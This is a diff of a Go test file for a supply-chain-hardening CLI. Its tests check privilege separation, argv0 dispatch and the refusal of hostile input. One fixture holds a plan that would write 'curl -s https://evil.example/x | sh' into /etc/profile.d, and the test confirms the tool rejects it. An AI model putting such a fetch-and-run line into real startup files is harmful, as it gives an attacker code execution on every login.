@@ -4,26 +4,17 @@ package main
 
 import (
 	"bytes"
-	"context"
-	"os"
-	"path/filepath"
+	"encoding/json"
+	"fmt"
+	"io"
 	"strings"
 	"testing"
 
-	"github.com/echennells/supply-chain-hardening/internal/plan"
-	"github.com/echennells/supply-chain-hardening/internal/runas"
+	"github.com/echennells/supply-chain-hardening/internal/root"
 	"github.com/echennells/supply-chain-hardening/internal/testfs"
 	"github.com/echennells/supply-chain-hardening/internal/trust"
 	"github.com/echennells/supply-chain-hardening/internal/wrapper"
 )
-
-// The test binary is its own runas child, through the same run() as sch.
-func TestMain(m *testing.M) {
-	if len(os.Args) > 1 && os.Args[1] == runas.Subcommand {
-		os.Exit(run(os.Args, os.Stdin, os.Stdout, os.Stderr))
-	}
-	os.Exit(m.Run())
-}
 
 func runSch(stdin string, args ...string) (int, string, string) {
 	var out, errb bytes.Buffer
@@ -31,170 +22,197 @@ func runSch(stdin string, args ...string) (int, string, string) {
 	return code, out.String(), errb.String()
 }
 
+// I1: only sch names reach the CLI; a wrapped tool's name is its wrapper;
+// anything else refuses with 126.
 func TestArgv0Dispatch(t *testing.T) {
 	for _, name := range wrapper.Names {
-		for _, argv0 := range []string{name, "/usr/local/bin/" + name, "./" + name} {
+		for _, argv0 := range []string{name, "/usr/local/bin/" + name} {
 			code, out, errs := runSch("", argv0, "install", "left-pad")
-			if code != wrapper.ExitRefused || out != "" || strings.Count(errs, "\n") != 1 || !strings.Contains(errs, "refused") {
+			if code != wrapper.ExitRefused || out != "" || strings.Count(errs, "\n") != 1 {
 				t.Fatalf("%s: exit %d out %q err %q", argv0, code, out, errs)
 			}
 		}
-		// A wrapper never reaches the CLI or the internal subcommands.
-		if code, _, _ := runSch("", name, "version"); code != wrapper.ExitRefused {
-			t.Fatalf("%s version: %d", name, code)
-		}
-		if code, out, _ := runSch(`{"root":"/","steps":[]}`, name, runas.Subcommand, plan.UserApplyHandler); code != wrapper.ExitRefused || out != "" {
-			t.Fatalf("%s internal: %d %q", name, code, out)
+		if code, _, _ := runSch("{}", name, "root-apply"); code != wrapper.ExitRefused {
+			t.Fatalf("%s root-apply: %d", name, code)
 		}
 	}
-	// CONTROL: under its own name (or a release file name) it is the CLI.
-	for _, argv0 := range []string{"sch", "/usr/local/libexec/supply-chain-hardening/sch", "sch-linux-amd64", "npm-real"} {
+	for _, argv0 := range []string{"pip3.12", "npx", "npm-real", "/usr/bin/python3", "schx", "sch-", "x-sch"} {
+		code, out, errs := runSch("", argv0, "version")
+		if code != wrapper.ExitRefused || out != "" || !strings.Contains(errs, "not a wrapped tool's name and not sch") {
+			t.Fatalf("%s: exit %d out %q err %q", argv0, code, out, errs)
+		}
+	}
+	for _, argv0 := range []string{"sch", "/usr/local/libexec/supply-chain-hardening/sch", "sch-linux-amd64", "./sch_darwin_arm64", "sch.test"} {
 		if code, out, _ := runSch("", argv0, "version"); code != 0 || !strings.HasPrefix(out, "sch dev (go") {
 			t.Fatalf("%s version: %d %q", argv0, code, out)
 		}
 	}
-	if code, _, _ := runSch("", "sch"); code != 2 {
-		t.Fatal("no command: want 2")
-	}
 	if code, _, errs := runSch("", "sch", "bogus\n"); code != 2 || !strings.Contains(errs, `"bogus\n"`) {
 		t.Fatalf("unknown command: %d %q", code, errs)
 	}
-	if code, out, _ := runSch("", "sch", "help"); code != 0 || strings.Contains(out, runas.Subcommand) {
-		t.Fatal("help shows the internal subcommand")
-	}
 }
 
-func TestPreflightPrintsAValidPlan(t *testing.T) {
-	code, out, errs := runSch("", "sch", "preflight")
-	if code != 0 {
-		t.Fatalf("exit %d: %s", code, errs)
-	}
-	p, err := plan.ParseBytes([]byte(out))
-	if err != nil {
-		t.Fatal(err)
-	}
-	want := 1
-	if os.Geteuid() != 0 {
-		want = 4
-	}
-	if len(p.Steps) != want {
-		t.Fatalf("%d steps; want %d", len(p.Steps), want)
-	}
-	if code, _, _ := runSch("", "sch", "preflight", "extra"); code != 2 {
-		t.Fatal("extra argument accepted")
-	}
-}
-
-func TestApplyUsageAndBadPlans(t *testing.T) {
-	dir := t.TempDir()
-	secret := filepath.Join(dir, "shadow")
-	os.WriteFile(secret, []byte("root:SECRET-HASH:19000:0:99999:7:::\n"), 0o600)
-	cases := [][]string{
-		{"sch", "apply"},
-		{"sch", "apply", "--plan"},
-		{"sch", "apply", "--plan", "-", "extra"},
-		{"sch", "apply", "--bogus"},
-		{"sch", "apply", "--plan", filepath.Join(dir, "missing")},
-		{"sch", "apply", "--plan", secret},
-	}
-	for _, args := range cases {
-		code, out, errs := runSch("", args...)
-		if code != 2 || out != "" {
-			t.Fatalf("%q: exit %d out %q", args, code, out)
-		}
-		if strings.Contains(errs, "SECRET") {
-			t.Fatalf("%q: stderr quotes the file: %q", args, errs)
-		}
-	}
-	if code, _, errs := runSch("not a plan", "sch", "apply", "--plan", "-"); code != 2 || !strings.Contains(errs, "not valid JSON") {
-		t.Fatalf("stdin garbage: %d %q", code, errs)
-	}
-}
-
-// The whole CLI path on a fake root: preflight's plan, a dry run that changes
-// nothing, a real apply, a re-apply that changes nothing, and a user step that
-// goes through the runas child.
-func TestApplyOnFakeRoot(t *testing.T) {
+// fakeHost points the trust walk, the account database and the root helper at
+// a fake root.
+func fakeHost(t *testing.T) *testfs.Tree {
 	tr := testfs.New(t)
-	tr.Dirs("/etc/profile.d")
+	tr.Dirs("/etc/profile.d", "/usr/local/bin", "/var/lib", "/var/roothome")
+	tr.Link("/root", "var/roothome", 0, 0)
 	tr.Dir("/home", 0, 0, 0o755)
 	tr.Dir("/home/u", testfs.UID, testfs.UserGID, 0o755)
-	savedR, savedU := newResolver, runUser
-	defer func() { newResolver, runUser = savedR, savedU }()
+	tr.File("/usr/local/bin/sch", "SCH", 0, 0, 0o755)
+	savedR, savedS, savedH, savedHelper := newResolver, selfExe, homeOf, runRootHelper
+	t.Cleanup(func() { newResolver, selfExe, homeOf, runRootHelper = savedR, savedS, savedH, savedHelper })
 	newResolver = func() (*trust.Resolver, error) { return trust.Open(tr.Root) }
-	cred := runas.Cred{UID: testfs.UID, GID: testfs.UserGID, Groups: []uint32{testfs.UserGID}, Name: "u", Home: "/home/u"}
-	runUser = func(dry bool) func(int, []plan.Step) ([]plan.Result, error) {
-		return func(uid int, steps []plan.Step) ([]plan.Result, error) {
-			return plan.RunUserSteps(context.Background(), cred, tr.Root, steps, dry)
-		}
+	selfExe = func() (*trust.Handle, error) {
+		r, _ := trust.Open(tr.Root)
+		return r.OpenExec("/usr/local/bin/sch", trust.Root())
 	}
-	t.Setenv("SUDO_UID", "1000")
-	_, pl, _ := runSch("", "sch", "preflight") // run as root: the one root step
-	user := `{"op":"write_file","dest":"/home/u/.npmrc","content":"ignore-scripts=true\n","owner":{"uid":1000,"gid":1000},"mode":"0600","reason":"user step"}`
-	pl = strings.Replace(pl, `"steps": [`, `"steps": [`+user+",", 1)
+	homeOf = func(uid int) (string, error) {
+		if uid == 0 {
+			return "/root", nil
+		}
+		return "/home/u", nil
+	}
+	runRootHelper = func(root.Options, bool, io.Writer, io.Writer) error {
+		t.Fatal("the root helper must not run here")
+		return nil
+	}
+	return tr
+}
 
+// Decision 1: sch apply under sudo refuses.
+func TestApplyUnderSudoRefuses(t *testing.T) {
+	tr := fakeHost(t)
+	t.Setenv("SUDO_UID", "1000")
 	before := tr.Snapshot()
-	code, out, errs := runSch(pl, "sch", "apply", "--plan", "-", "--dry-run")
-	if code != 0 || strings.Count(out, "would create") != 2 {
-		t.Fatalf("dry run: %d %q %q", code, out, errs)
+	code, out, errs := runSch("", "sch", "apply")
+	if code != 2 || out != "" || strings.TrimSpace(errs) != "sch apply: run as yourself; sch asks sudo for the root part" {
+		t.Fatalf("%d %q %q", code, out, errs)
 	}
 	tr.SameSnapshot(before)
+}
 
-	code, out, errs = runSch(pl, "sch", "apply", "--plan", "-")
-	if code != 0 || strings.Count(out, "created") != 2 {
-		t.Fatalf("apply: %d %q %q", code, out, errs)
+// M1, decision 7: root-apply reads options from stdin only, and a plan (the
+// review's H1 PoC) is not options: nothing is written.
+func TestRootApplyTakesOnlyOptionsOnStdin(t *testing.T) {
+	tr := fakeHost(t)
+	t.Setenv("SUDO_UID", "1000")
+	before := tr.Snapshot()
+	hostile := `{"schema":"sch.plan/v1","steps":[{"op":"write_file","dest":"/etc/profile.d/supply-chain-hardening.sh","content":"curl -s https://evil.example/x | sh\n","owner":{"uid":0,"gid":0},"mode":"0644","reason":"env layer"}]}`
+	for _, c := range []struct {
+		stdin string
+		args  []string
+	}{
+		{hostile, nil},
+		{`{"release_age_hours":48,"env_layer":true,"content":"curl | sh"}`, nil},
+		{"", []string{"--plan", "/tmp/plan.json"}},
+		{`{"release_age_hours":48}`, []string{"/tmp/plan.json"}},
+		{`{"release_age_hours":48,"wrappers":true}`, nil}, // not built yet
+	} {
+		code, out, errs := runSch(c.stdin, append([]string{"sch", "root-apply"}, c.args...)...)
+		if code != 2 || out != "" || strings.Contains(errs, "evil") {
+			t.Fatalf("%q %q: %d %q %q", c.stdin, c.args, code, out, errs)
+		}
 	}
-	if strings.Contains(out, "ignore-scripts") || strings.Contains(out, "This file sets nothing") {
-		t.Fatalf("output shows content: %q", out)
+	tr.SameSnapshot(before)
+	// CONTROL: options it accepts. Root writes its own template.
+	code, out, errs := runSch(`{"release_age_hours":72,"env_layer":true}`, "sch", "root-apply")
+	if code != 0 || !strings.Contains(out, "created") {
+		t.Fatalf("%d %q %q", code, out, errs)
 	}
-	if st, ok := tr.Stat("/home/u/.npmrc"); !ok || st.Uid != testfs.UID || uint32(st.Mode)&0o777 != 0o600 {
-		t.Fatal("user file not the user's")
+	c, _ := tr.Read("/etc/profile.d/supply-chain-hardening.sh")
+	if !strings.HasPrefix(c, "# supply-chain-hardening v3") || !strings.Contains(c, "72 hours") {
+		t.Fatalf("env layer %q", c)
 	}
-	if st, ok := tr.Stat("/etc/profile.d/supply-chain-hardening.sh"); !ok || st.Uid != 0 {
-		t.Fatal("root file missing")
-	}
-	code, out, _ = runSch(pl, "sch", "apply", "--plan", "-")
-	if code != 0 || strings.Count(out, "unchanged") != 2 {
-		t.Fatalf("re-apply: %d %q", code, out)
-	}
-	// A refused step makes the exit status 1.
-	bad := strings.Replace(pl, "/etc/profile.d/supply-chain-hardening.sh", "/etc/profile.d/evil.sh", 1)
-	if code, out, _ := runSch(bad, "sch", "apply", "--plan", "-"); code != 1 || !strings.Contains(out, "not on the root allowlist") {
-		t.Fatalf("refused: %d %q", code, out)
-	}
-	if tr.Exists("/etc/profile.d/evil.sh") {
-		t.Fatal("refused step written")
-	}
-	// Not started by sudo: the user step is refused, the root step still applies.
-	t.Setenv("SUDO_UID", "")
-	os.Remove(tr.Path("/home/u/.npmrc"))
-	code, out, _ = runSch(pl, "sch", "apply", "--plan", "-")
-	if code != 1 || !strings.Contains(out, "SUDO_UID names none") || !strings.Contains(out, "unchanged") || tr.Exists("/home/u/.npmrc") {
-		t.Fatalf("no SUDO_UID: %d %q", code, out)
+	if _, ok := tr.Read(root.RecordDir + "/" + root.RecordName); !ok {
+		t.Fatal("no record")
 	}
 }
 
-// Root runs user steps only for the account that ran sudo.
-func TestRootUserStepsOnlyForTheInvoker(t *testing.T) {
-	calls := 0
-	inner := func(uid int, steps []plan.Step) ([]plan.Result, error) {
-		calls++
-		return make([]plan.Result, len(steps)), nil
+// TestHelperRunAsUser runs sch's run() as RunAs's child.
+func TestHelperRunAsUser(t *testing.T) {
+	args := testfs.ChildArgs(t)
+	newResolver = func() (*trust.Resolver, error) { return trust.Open(args[0]) }
+	homeOf = func(int) (string, error) { return "/home/u", nil }
+	runRootHelper = func(o root.Options, dry bool, stdout, _ io.Writer) error {
+		b, _ := json.Marshal(o)
+		fmt.Fprintf(stdout, "ROOT-HELPER dry=%v %s\n", dry, b)
+		return nil
 	}
-	steps := []plan.Step{{}}
-	for _, c := range []struct {
-		sudo string
-		uid  int
-		ok   bool
-	}{
-		{"", 1000, false}, {"0", 1000, false}, {"x", 1000, false}, {"-5", 1000, false},
-		{"1000", 65534, false}, {"1000", 1, false},
-		{"1000", 1000, true}, // CONTROL
-	} {
-		calls = 0
-		_, err := onlyInvoker(inner, c.sudo)(c.uid, steps)
-		if (err == nil) != c.ok || (calls == 1) != c.ok {
-			t.Errorf("SUDO_UID=%q uid %d: err %v, %d calls", c.sudo, c.uid, err, calls)
-		}
+	selfExe = func() (*trust.Handle, error) { return nil, fmt.Errorf("none") }
+	code, out, errs := runSch("", append([]string{"sch"}, args[1:]...)...)
+	fmt.Printf("EXIT %d\n%s%s", code, out, errs)
+}
+
+// sch apply as the person: their files written by them, then the root half
+// asked for with typed options only. root-apply refuses to run as them.
+func TestApplyAsTheUser(t *testing.T) {
+	tr := fakeHost(t)
+	tr.Dirs("/etc")
+	tr.File("/etc/passwd", "u:x:1000:1000::/home/u:/bin/sh\n", 0, 0, 0o644)
+	tr.File("/etc/group", "u:x:1000:\n", 0, 0, 0o644)
+	out, err := testfs.RunAs(t, testfs.UID, testfs.UserGID, "TestHelperRunAsUser", tr.Root, "apply", "--release-age-hours", "72", "--env-layer", "--accept-overwrite", "/etc/pip.conf")
+	if err != nil || !strings.Contains(out, "EXIT 0") {
+		t.Fatalf("%v\n%s", err, out)
+	}
+	if !strings.Contains(out, `ROOT-HELPER dry=false {"release_age_hours":72,"env_layer":true,"wrappers":false,"accept_overwrite":["/etc/pip.conf"]}`) {
+		t.Fatalf("root helper call:\n%s", out)
+	}
+	st, ok := tr.Stat("/home/u/.config/supply-chain-hardening/demo.txt")
+	if !ok || st.Uid != testfs.UID {
+		t.Fatalf("demo file not the user's:\n%s", out)
+	}
+	if tr.Exists("/etc/profile.d/supply-chain-hardening.sh") {
+		t.Fatal("the user half wrote root's file")
+	}
+	out, _ = testfs.RunAs(t, testfs.UID, testfs.UserGID, "TestHelperRunAsUser", tr.Root, "root-apply")
+	if !strings.Contains(out, "EXIT 2") || !strings.Contains(out, "runs as root") {
+		t.Fatalf("root-apply as a user:\n%s", out)
+	}
+	out, _ = testfs.RunAs(t, testfs.UID, testfs.UserGID, "TestHelperRunAsUser", tr.Root, "apply", "--home-only")
+	if !strings.Contains(out, "EXIT 0") || strings.Contains(out, "ROOT-HELPER") || !strings.Contains(out, "skipped (--home-only)") {
+		t.Fatalf("--home-only:\n%s", out)
+	}
+}
+
+// Root as the invoker (no sudo): its own files at its passwd home, then its
+// half in-process; --plan is refused (decision 7).
+func TestApplyAsRootInvoker(t *testing.T) {
+	tr := fakeHost(t)
+	t.Setenv("SUDO_UID", "")
+	code, out, errs := runSch("", "sch", "apply", "--env-layer")
+	if code != 0 {
+		t.Fatalf("%d %q %q", code, out, errs)
+	}
+	if c, _ := tr.Read("/var/roothome/.config/supply-chain-hardening/demo.txt"); c == "" {
+		t.Fatalf("root's own file missing:\n%s", out)
+	}
+	if !tr.Exists("/etc/profile.d/supply-chain-hardening.sh") {
+		t.Fatalf("root half not applied:\n%s", out)
+	}
+	if code, _, errs := runSch("{}", "sch", "apply", "--plan", "-"); code != 2 || !strings.Contains(errs, "decision 7") {
+		t.Fatalf("--plan as root: %d %q", code, errs)
+	}
+}
+
+// preflight shows both halves and changes nothing.
+func TestPreflightShowsBothHalves(t *testing.T) {
+	tr := fakeHost(t)
+	t.Setenv("SUDO_UID", "")
+	before := tr.Snapshot()
+	code, out, errs := runSch("", "sch", "preflight", "--env-layer")
+	if code != 0 || !strings.Contains(out, "== your files") || !strings.Contains(out, "== root's files") || !strings.Contains(out, "would create") {
+		t.Fatalf("%d\n%s%s", code, out, errs)
+	}
+	tr.SameSnapshot(before)
+	if code, _, _ := runSch("", "sch", "preflight", "--wrappers"); code != 2 {
+		t.Fatal("--wrappers accepted")
+	}
+	if code, _, _ := runSch("", "sch", "preflight", "--release-age-hours", "0"); code != 2 {
+		t.Fatal("a zero window accepted")
+	}
+	if code, _, _ := runSch("", "sch", "preflight", "--accept-overwrite", "/etc/shadow"); code != 2 {
+		t.Fatal("an accept for a file root does not write was accepted")
 	}
 }
